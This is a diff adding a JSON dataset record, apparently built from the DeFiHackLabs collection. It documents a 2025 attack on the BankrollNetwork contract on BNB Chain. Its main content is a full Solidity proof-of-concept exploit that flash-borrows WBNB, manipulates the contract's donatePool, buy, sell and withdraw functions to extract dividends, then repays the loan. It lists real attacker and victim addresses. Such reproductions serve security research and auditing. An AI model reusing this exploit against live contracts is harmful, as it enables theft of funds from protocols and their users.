@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20250601_bankrollnetw",
+  "slug": "bankrollnetwork_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "BankrollNetwork",
+  "attack_date": "2025-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0xAdEfb902CaB716B8043c5231ae9A50b8b4eE7c4e#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : 24.5 WBNB\n// Attacker : https://bscscan.com/address/0x2dea406bb3bea68d6be8d9ef0071fdf63082fb52\n// Attack Contract : https://bscscan.com/address/0xe63a5c681cacb8484c8a989cfdd41b8e3b7a2be2\n// Vulnerable Contract : https://bscscan.com/address/0xAdEfb902CaB716B8043c5231ae9A50b8b4eE7c4e\n// Attack Tx : https://bscscan.com/tx/0x7226b3947c7e8651982e5bd777bca52d03ea31d19b515dec123595a4435ae22c\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xAdEfb902CaB716B8043c5231ae9A50b8b4eE7c4e#code\n\n// @Analysis\n// Post-mortem : https://x.com/Phalcon_xyz/status/1943518566831296566\n// Twitter Guy : https://x.com/TenArmorAlert/status/1935618109802459464\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\ncontract BankrollNetwork is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 51_715_418 - 1;\n    uint256 borrow_amount;\n    \n    IWBNB WBNB = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    IUniswapV2Pair pair = IUniswapV2Pair(0x16b9a82891338f9bA80E2D6970FddA79D1eb0daE);\n    IBankrollNetworkStack bankRollNetwork = IBankrollNetworkStack(0xAdEfb902CaB716B8043c5231ae9A50b8b4eE7c4e);\n    \n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = address(WBNB);\n    }\n\n    function testExploit() public balanceLog {\n        emit log_named_decimal_uint(\"[Begin] Attacker WBNB before exploit\", WBNB.balanceOf(address(this)), 18);\n\n        borrow_amount = 2_000 ether;\n        pair.swap(0, borrow_amount, address(this), \"0x3030\");\n\n        emit log_named_decimal_uint(\"[End] Attacker WBNB after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n    \n      \n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        WBNB.approve(address(bankRollNetwork), type(uint256).max);\n        \n        emit log_named_decimal_uint(\"[Before] Attacker bank roll balance\", bankRollNetwork.myTokens(), 0);\n        emit log_named_decimal_uint(\"[Before] Attacker bank roll dividends\", bankRollNetwork.myDividends(), 0);\n                       \n        bankRollNetwork.donatePool(1000 ether);\n        \n        bankRollNetwork.buy(240 ether);\n        \n        emit log_named_decimal_uint(\"[After] Attacker bank roll balance\", bankRollNetwork.myTokens(), 0);\n        emit log_named_decimal_uint(\"[After] Attacker bank roll dividends\", bankRollNetwork.myDividends(), 0);\n        \n        bankRollNetwork.sell(bankRollNetwork.myTokens());\n        \n        uint256 topUp = 94064984776383565540;\n        WBNB.transfer(address(bankRollNetwork), topUp);\n        \n        bankRollNetwork.withdraw();\n        \n        uint256 repay_amount = 2005200000000000000000;\n        WBNB.transfer(address(pair), repay_amount);\n}\n\n\t receive() external payable {}\n}\n        \n     interface IBankrollNetworkStack {\n\tfunction donatePool(uint256 tokenAmount) external;     \n\tfunction buy(uint256 tokenAmount) external returns (uint256);\n\tfunction sell(uint256 tokenAmount) external;\n\tfunction myTokens() external view returns (uint256);\n\tfunction myDividends() external view returns (uint256);\n\tfunction withdraw() external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-06/BankrollNetwork_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "24.5 WBNB",
+    "references": [
+      "https://x.com/Phalcon_xyz/status/1943518566831296566",
+      "https://x.com/TenArmorAlert/status/1935618109802459464"
+    ]
+  }
+}
